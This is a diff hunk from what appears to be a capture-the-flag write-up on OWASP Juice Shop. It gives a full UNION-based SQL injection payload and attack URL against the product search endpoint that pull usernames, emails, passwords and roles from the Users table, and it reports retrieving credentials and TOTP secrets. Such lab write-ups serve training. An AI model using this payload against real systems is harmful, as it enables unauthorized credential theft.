@@ -7,7 +7,7 @@
 4. Craft UNION injection to extract user data
 5. Match column count (9 columns) from original query
 6. Inject payload: `')) UNION SELECT id, username, email, password, role, '6', '7', '8', '9' FROM Users--`
-7. Full URL: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=')) UNION SELECT id, username, email, password, role, '6', '7', '8', '9' FROM Users--`
+7. Full URL: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=x')) UNION SELECT id, username, email, password, role, '6', '7', '8', '9' FROM Users--`
 8. Successfully retrieve all user credentials including passwords, emails, roles, and TOTP secrets
 
 ### Techniques used
